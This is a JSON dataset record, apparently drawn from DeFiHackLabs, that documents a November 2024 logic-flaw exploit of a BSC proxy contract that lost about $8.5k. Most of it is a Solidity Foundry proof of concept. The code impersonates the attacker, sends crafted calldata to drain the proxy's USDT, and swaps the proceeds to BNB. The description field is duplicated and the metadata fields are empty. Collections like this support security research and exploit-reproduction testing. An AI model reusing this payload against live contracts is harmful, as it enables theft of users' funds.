@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20241124_proxy_b7e1",
+  "slug": "proxyb7e1_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "Proxy_b7e1",
+  "attack_date": "2024-11-24",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Proxy_b7e1 - Logic Flaw - Lost: 8.5k USD - Lost: 8.5k USD",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : $8.5k\n// Attacker : https://bscscan.com/address/0x9f2ecec0145242c094b17807f299ce552a625ac5\n// Attack Contract : https://bscscan.com/address/0x9b78b5d9febce2b8868ea6ee2822cb482a85ad74\n// Vulnerable Contract : https://bscscan.com/address/0xb7e1d1372f2880373d7c5a931cdbaa73c38663c6\n// Attack Tx : https://bscscan.com/tx/0x864d33d006e5c39c9ee8b35be5ae05a2013e556be3e078e2881b0cc6281bb265\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xb7e1d1372f2880373d7c5a931cdbaa73c38663c6\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1860867560885150050\n// Twitter Guy : https://x.com/TenArmorAlert/status/1860867560885150050\n// Hacking God : N/A\n\naddress constant PancakeRouter = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\naddress constant BEP20USDT = 0x55d398326f99059fF775485246999027B3197955;\naddress constant ERC1967Proxy = 0xb7E1D1372f2880373d7C5a931cDbAA73C38663C6;\naddress constant wbnb = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant attacker = 0x9f2eceC0145242c094b17807f299Ce552A625ac5;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 44294726);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        // deal(BEP20USDT, address(attC), 8484920000000000000000);\n        attC.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n        emit log_named_decimal_uint(\"after attack: balance of address(attC)\", IERC20(0x7570FDAd10010A06712cae03D2fC2B3A53640aa4).balanceOf(address(attC)), 18);\n    }\n}\n\ncontract AttackerC {\n    constructor() {}\n\n    function attack() external {\n        uint256 proxyUsdtBal = IBEP20USDT(BEP20USDT).balanceOf(ERC1967Proxy);\n        bytes32 fixedData1 = hex\"000001baffffe897231d193affff3120000000e19c552ef6e3cf430838298000\";\n        bytes memory data = abi.encodePacked(\n            bytes4(0x9b3e9b92),\n            abi.encode(\n                address(BEP20USDT),\n                fixedData1,\n                uint256(0),\n                uint256(1),\n                uint256(192),\n                uint256(224),\n                uint256(0),\n                uint256(0)\n            )\n        );\n        (bool c2, ) = ERC1967Proxy.call(data);\n\n        uint256 nextOrderId = IERC1967Proxy(ERC1967Proxy).nextOrderId();\n        bytes32 fixedData2 = hex\"fffffffffffffffffffffffffffffffffffffffffffffffffffff8cd94b80000\";\n        bytes memory data2 = abi.encodePacked(\n            bytes4(0x9b3e9b92),\n            abi.encode(\n                address(BEP20USDT),\n                fixedData2,\n                uint256(0),\n                uint256(1),\n                uint256(192),\n                uint256(256),\n                uint256(1),\n                nextOrderId,\n                uint256(1),\n                uint256(proxyUsdtBal)\n            )\n        );\n        (bool c4, ) = ERC1967Proxy.call(data2);\n\n        uint256 selfBal = IBEP20USDT(BEP20USDT).balanceOf(address(this));\n\n        IBEP20USDT(BEP20USDT).approve(PancakeRouter, type(uint256).max);\n        \n        address[] memory path = new address[](2);\n        path[0] = BEP20USDT;\n        path[1] = wbnb;\n        IPancakeRouter(payable(PancakeRouter)).swapExactTokensForETHSupportingFeeOnTransferTokens(\n            selfBal,\n            0,\n            path,\n            tx.origin,\n            block.timestamp\n        );\n    } \n}\n\ninterface IERC1967Proxy {\n    function nextOrderId() external view returns (uint256);\n}\n\ninterface IBEP20USDT {\n\tfunction balanceOf(address) external returns (uint256);\n\tfunction approve(address, uint256) external returns (bool); \n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-11/proxy_b7e1_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "8.5k USD"
+  }
+}
